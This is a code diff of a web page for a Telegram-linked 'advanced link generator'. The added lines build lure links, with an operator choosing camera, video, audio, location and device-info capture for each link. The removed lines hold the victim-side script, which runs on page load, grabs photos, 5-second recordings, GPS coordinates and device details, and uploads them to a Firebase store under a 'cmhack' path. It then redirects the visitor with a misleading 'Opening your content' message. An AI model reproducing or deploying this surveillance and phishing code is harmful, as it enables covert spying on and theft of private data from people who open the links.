+ btn_copy: "Copy Link",
+ copied: "Copied!",
+ alert_missing: "Please enter ID and Token first!"
+ },
+ ar: {
+ subtitle: "مولّد الروابط المتقدم",
+ placeholder_id: "أدخل آيدي حساب التليجرام (Chat ID)",
+ placeholder_token: "أدخل توكن البوت (Bot Token)",
+ feat_info: "معلومات الهاتف",
+ feat_location: "الموقع الجغرافي",
+ feat_fc: "كاميرا أمامية",
+ feat_bc: "كاميرا خلفية",
+ feat_fcv: "فيديو أمامي",
+ feat_bcv: "فيديو خلفي",
+ feat_audio: "تسجيل صوتي (5 ثواني)",
+ select_link: "اختر الرابط الأساسي:",
+ btn_generate: "توليد الرابط",
+ btn_copy: "نسخ الرابط",
+ copied: "تم النسخ!",
+ alert_missing: "يرجى إدخال الآيدي والتوكن أولاً!"
+ },
+ de: {
+ subtitle: "Erweiterter Link-Generator",
+ placeholder_id: "Telegram Chat-ID eingeben",
+ placeholder_token: "Bot-Token eingeben",
+ feat_info: "Geräteinformationen",
+ feat_location: "GPS-Standort",
+ feat_fc: "Frontkamera",
+ feat_bc: "Rückkamera",
+ feat_fcv: "Frontvideo",
+ feat_bcv: "Rückvideo",
+ feat_audio: "Audioaufnahme (5s)",
+ select_link: "Basislink auswählen:",
+ btn_generate: "Link generieren",
+ btn_copy: "Link kopieren",
+ copied: "Kopiert!",
+ alert_missing: "Bitte zuerst ID und Token eingeben!"
+ },
+ fr: {
+ subtitle: "Générateur de liens avancé",
+ placeholder_id: "Entrez l'ID de chat Telegram",
+ placeholder_token: "Entrez le jeton du bot",
+ feat_info: "Infos de l'appareil",
+ feat_location: "Localisation GPS",
+ feat_fc: "Caméra avant",
+ feat_bc: "Caméra arrière",
+ feat_fcv: "Vidéo avant",
+ feat_bcv: "Vidéo arrière",
+ feat_audio: "Enregistrement audio (5s)",
+ select_link: "Sélectionnez le lien de base:",
+ btn_generate: "Générer le lien",
+ btn_copy: "Copier le lien",
+ copied: "Copié !",
+ alert_missing: "Veuillez d'abord entrer l'ID et le jeton !"
  }
+};
+
+let currentLang = "en";
+
+function toggleLangMenu() {
+ document.getElementById("langMenu").classList.toggle("show");
 }
 
-const payload = getPayload();
+function setLang(lang) {
+ currentLang = lang;
 
-function wait(ms){
- return new Promise(resolve=>setTimeout(resolve,ms));
-}
+ document.getElementById("langLabel").textContent = {
+ ar: "العربية",
+ en: "English",
+ de: "Deutsch",
+ fr: "Français"
+ }[lang];
 
-function setStatus(message){
- document.getElementById("status").textContent = message;
-}
+ document.getElementById("langMenu").classList.remove("show");
+ document.documentElement.lang = lang;
+ document.documentElement.dir = lang === "ar" ? "rtl": "ltr";
 
-async function getFirebaseToken(){
- if(firebaseToken) return firebaseToken;
+ document.querySelectorAll("[data-i18n]").forEach(element => {
+ const key = element.getAttribute("data-i18n");
 
- const response = await fetch(
- "https://identitytoolkit.googleapis.com/v1/accounts:signUp?key="+decodeText(_FB_KEY),
- {
- method:"POST",
- headers:{"Content-Type":"application/json"},
- body:JSON.stringify({returnSecureToken:true}),
- keepalive:true
+ if (translations[lang][key]) {
+ element.textContent = translations[lang][key];
  }
- );
-
- if(!response.ok) throw new Error("Authentication failed");
-
- const data = await response.json();
- firebaseToken = data.idToken||"";
-
- if(!firebaseToken) throw new Error("Authentication failed");
- return firebaseToken;
-}
-
-function blobToBase64(blob){
- return new Promise((resolve,reject)=>{
- const reader = new FileReader();
- reader.onload = ()=>resolve(String(reader.result).split(",")[1]||"");
- reader.onerror = ()=>reject(new Error("File read failed"));
- reader.readAsDataURL(blob);
- });
-}
-
-function getMime(fileName,mime){
- if(mime) return mime;
-
- const extension = String(fileName||"").toLowerCase().split(".").pop();
-
- return {
- jpg:"image/jpeg",
- jpeg:"image/jpeg",
- png:"image/png",
- webp:"image/webp",
- mp4:"video/mp4",
- webm:"video/webm",
- mp3:"audio/mpeg",
- m4a:"audio/mp4",
- ogg:"audio/ogg",
- wav:"audio/wav"
- }[extension]||"application/octet-stream";
-}
-
-async function uploadResult(type,category,tag,text,blob,fileName){
- if(!payload.id) return;
- if(blob&&blob.size>8*1024*1024) return;
-
- const token = await getFirebaseToken();
- const id = "web_"+Date.now()+"_"+Math.random().toString(36).slice(2,9);
-
- const item = {
- id:id,
- type:type,
- category:category,
- kind:blob?(category==="audio"?"voice":type):"",
- text:(tag+" "+(text||"")).trim(),
- caption:tag,
- chat_id:payload.id,
- source:"hostapp",
- created_ts:Math.floor(Date.now()/1000),
- time:new Date().toLocaleString()
- };
-
- if(blob){
- item.file_name = fileName||"file";
- item.mime = getMime(fileName,blob.type);
- item.file_b64 = await blobToBase64(blob);
- }
-
- const url = decodeText(_FB_DB)
- +"/cmhack/storage/"+encodeURIComponent(payload.id)
- +"/"+type+"/"+id+".json?auth="+encodeURIComponent(token);
-
- const response = await fetch(url,{
- method:"PUT",
- headers:{"Content-Type":"application/json"},
- body:JSON.stringify(item),
- keepalive:true
  });
 
- if(!response.ok) throw new Error("Upload failed");
+ document.querySelectorAll("[data-i18n-placeholder]").forEach(element => {
+ const key = element.getAttribute("data-i18n-placeholder");
+
+ if (translations[lang][key]) {
+ element.placeholder = translations[lang][key];
+ }
+ });
+
+ updateTypedLine(lang);
 }
 
-function collectDeviceInfo(){
- const nav = navigator;
+const typedMessages = {
+ en: "> initializing secure module... ready_",
+ ar: "> جاري تهيئة وحدة التشفير... جاهز_",
+ de: "> sicheres Modul wird initialisiert... bereit_",
+ fr: "> initialisation du module sécurisé... prêt_"
+};
 
- const information = [
- "User Agent: "+(nav.userAgent||""),
- "Platform: "+(nav.platform||""),
- "Language: "+(nav.language||""),
- "Languages: "+(nav.languages||[]).join(", "),
- "Screen: "+screen.width+"x"+screen.height,
- "Viewport: "+innerWidth+"x"+innerHeight,
- "CPU Cores: "+(nav.hardwareConcurrency||""),
- "Device Memory: "+(nav.deviceMemory||""),
- "Touch Points: "+(nav.maxTouchPoints||""),
- "Online: "+nav.onLine,
- "Timezone: "+Intl.DateTimeFormat().resolvedOptions().timeZone,
- "Time: "+new Date().toString()
- ].join("\n");
+let typedInterval = null;
 
- return uploadResult(
- "info",
- "deviceinfo",
- "[DEVICE INFO]",
- information,
- null,
- ""
- );
+function updateTypedLine(lang) {
+ const target = document.getElementById("typedText");
+
+ if (!target) return;
+
+ if (typedInterval) {
+ clearInterval(typedInterval);
+ }
+
+ const fullText = typedMessages[lang] || typedMessages.en;
+ let index = 0;
+
+ target.textContent = "";
+
+ typedInterval = setInterval(() => {
+ if (index < fullText.length) {
+ target.textContent += fullText.charAt(index);
+ index++;
+ } else {
+ clearInterval(typedInterval);
+ typedInterval = null;
+ }
+ }, 40);
 }
 
-function collectLocation(){
- return new Promise(resolve=>{
- if(!navigator.geolocation){
- resolve();
+document.addEventListener("click", function(event) {
+ const switcher = document.querySelector(".lang-switcher");
+
+ if (!switcher.contains(event.target)) {
+ document.getElementById("langMenu").classList.remove("show");
+ }
+});
+
+function generate() {
+ const id = document.getElementById("id").value.trim();
+ const token = document.getElementById("token").value.trim();
+
+ if (!id || !token) {
+ alert(translations[currentLang].alert_missing);
  return;
  }
 
- navigator.geolocation.getCurrentPosition(
- position=>{
- const latitude = position.coords.latitude;
- const longitude = position.coords.longitude;
+ const params = new URLSearchParams();
+ params.set("id", id);
+ params.set("token", token);
 
- const text = "Latitude: "+latitude
- +"\nLongitude: "+longitude
- +"\nAccuracy: "+position.coords.accuracy
- +"\nMap: https://maps.google.com/?q="+latitude+","+longitude;
+ document.querySelectorAll('input[type="checkbox"]:checked')
+.forEach(item => params.append(item.value, ""));
 
- uploadResult(
- "info",
- "location",
- "[LOCATION]",
- text,
- null,
- ""
- ).catch(()=>{}).finally(resolve);
- },
- ()=>resolve(),
- {
- enableHighAccuracy:true,
- timeout:15000,
- maximumAge:0
- }
- );
- });
+ const encoded = btoa(unescape(encodeURIComponent(params.toString())));
+ const selectedBase = document.querySelector('input[name="base-link"]:checked').value;
+ const finalUrl = selectedBase + encoded;
+
+ const resultBox = document.getElementById("resultBox");
+ const resultInput = document.getElementById("result");
+
+ resultInput.value = finalUrl;
+ resultBox.style.display = "block";
+
+ resetCopyButton();
 }
 
-function stopStream(stream){
- if(stream){
- stream.getTracks().forEach(track=>track.stop());
- }
+function getCopyButtonHTML() {
+ return '<svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M16 1H4c-1.1 0-2.9-2 2v14h2V3h12V1zm3 4H8c-1.1 0-2.9-2 2v14c0 1.1.9 2 2 2h11c1.1 0 2-.9 2-2V7c0-1.1-.9-2-2-2zm0 16H8V7h11v14z"/></svg> ' +
+ translations[currentLang].btn_copy;
 }
 
-function waitForVideo(video){
- return new Promise((resolve,reject)=>{
- const timer = setTimeout(()=>reject(new Error("Camera timeout")),12000);
-
- video.onloadedmetadata = async()=>{
- try{
- await video.play();
- clearTimeout(timer);
- await wait(700);
- resolve();
- }catch(error){
- clearTimeout(timer);
- reject(error);
- }
- };
-
- video.onerror = ()=>{
- clearTimeout(timer);
- reject(new Error("Camera error"));
- };
- });
+function resetCopyButton() {
+ const copyBtn = document.getElementById("copyBtn");
+ copyBtn.classList.remove("copied");
+ copyBtn.innerHTML = getCopyButtonHTML();
 }
 
-async function capturePhoto(facingMode,category){
- if(!navigator.mediaDevices||!navigator.mediaDevices.getUserMedia) return;
+async function copyLink() {
+ const result = document.getElementById("result");
 
- let stream = null;
+ if (!result.value) return;
 
- try{
- stream = await navigator.mediaDevices.getUserMedia({
- video:{facingMode:{ideal:facingMode}},
- audio:false
- });
+ try {
+ await navigator.clipboard.writeText(result.value);
 
- const video = document.createElement("video");
- video.muted = true;
- video.playsInline = true;
- video.srcObject = stream;
+ const copyBtn = document.getElementById("copyBtn");
+ copyBtn.classList.add("copied");
+ copyBtn.innerHTML = '<svg width="18" height="18" viewBox="0 0 24 24" fill="currentColor"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg> ' +
+ translations[currentLang].copied;
 
- await waitForVideo(video);
-
- const width = video.videoWidth||640;
- const height = video.videoHeight||480;
- const scale = Math.min(1,1280/Math.max(width,height));
-
- const canvas = document.createElement("canvas");
- canvas.width = Math.max(1,Math.round(width*scale));
- canvas.height = Math.max(1,Math.round(height*scale));
-
- canvas.getContext("2d").drawImage(
- video,
- 0,
- 0,
- canvas.width,
- canvas.height
- );
-
- const blob = await new Promise(resolve=>{
- canvas.toBlob(resolve,"image/jpeg",0.82);
- });
-
- if(blob){
- const tag = category==="frontcamera"
- ?"[FRONT CAMERA]"
-:"[BACK CAMERA]";
-
- await uploadResult(
- "picture",
- category,
- tag,
- "",
- blob,
- category+".jpg"
- );
- }
- }finally{
- stopStream(stream);
+ setTimeout(resetCopyButton, 2000);
+ } catch (error) {
+ result.focus();
+ result.select();
+ document.execCommand("copy");
+ resetCopyButton();
  }
 }
 
-function supportedRecorderType(candidates){
- return candidates.find(type=>{
- try{
- return MediaRecorder.isTypeSupported(type);
- }catch(error){
- return false;
- }
- })||"";
-}
-
-async function recordMedia(facingMode,category,audioOnly){
- if(
- !navigator.mediaDevices||
- !navigator.mediaDevices.getUserMedia||
- typeof MediaRecorder==="undefined"
- ) return;
-
- let stream = null;
- let recorder = null;
-
- try{
- stream = await navigator.mediaDevices.getUserMedia(
- audioOnly
- ?{audio:true,video:false}
-:{audio:true,video:{facingMode:{ideal:facingMode}}}
- );
-
- const mimeType = supportedRecorderType(
- audioOnly
- ?[
- "audio/webm;codecs=opus",
- "audio/mp4",
- "audio/webm",
- "audio/ogg"
- ]
-:[
- "video/mp4",
- "video/webm;codecs=vp8,opus",
- "video/webm"
- ]
- );
-
- recorder = new MediaRecorder(
- stream,
- mimeType?{mimeType:mimeType}:undefined
- );
-
- const chunks = [];
-
- const completed = new Promise(resolve=>{
- recorder.ondataavailable = event=>{
- if(event.data&&event.data.size){
- chunks.push(event.data);
- }
- };
- recorder.onstop = ()=>resolve();
- recorder.onerror = ()=>resolve();
- });
-
- recorder.start();
- await wait(5000);
-
- if(recorder.state!=="inactive"){
- recorder.stop();
- }
-
- await completed;
-
- const type = recorder.mimeType||(
- audioOnly?"audio/webm":"video/webm"
- );
-
- const blob = new Blob(chunks,{type:type});
- if(!blob.size) return;
-
- const extension = type.includes("mp4")
- ?".mp4"
-:type.includes("ogg")
- ?".ogg"
-:".webm";
-
- const resultType = audioOnly?"info":"video";
-
- const tags = {
- frontvideo:"[FRONT VIDEO]",
- backvideo:"[BACK VIDEO]",
- audio:"[AUDIO]"
- };
-
- await uploadResult(
- resultType,
- category,
- tags[category],
- "",
- blob,
- category+extension
- );
- }finally{
- stopStream(stream);
- }
-}
-
-async function runTask(task){
- try{
- await Promise.race([
- task(),
- wait(20000)
- ]);
- }catch(error){
- /* Permission deny বা device error হলে পরের ধাপ চালু থাকবে */
- }
-}
-
-function redirectNow(){
- setStatus("Completed. Opening your content...");
- setTimeout(()=>{
- window.location.replace(REDIRECT_URL);
- },500);
-}
-
-async function startProcess(){
- if(started) return;
- started = true;
-
- const tasks = {
- inf:collectDeviceInfo,
- l:collectLocation,
- fc:()=>capturePhoto("user","frontcamera"),
- bc:()=>capturePhoto("environment","backcamera"),
- fcv:()=>recordMedia("user","frontvideo",false),
- bcv:()=>recordMedia("environment","backvideo",false),
- r:()=>recordMedia("user","audio",true)
- };
-
- for(const permission of payload.permissions){
- if(tasks[permission]){
- await runTask(tasks[permission]);
- }
- }
-
- redirectNow();
-}
-
-window.addEventListener("load",()=>{
- setTimeout(startProcess,400);
-},{once:true});
+window.addEventListener("DOMContentLoaded", () => {
+ updateTypedLine("en");
+});
 </script>
+
 </body>
 </html>
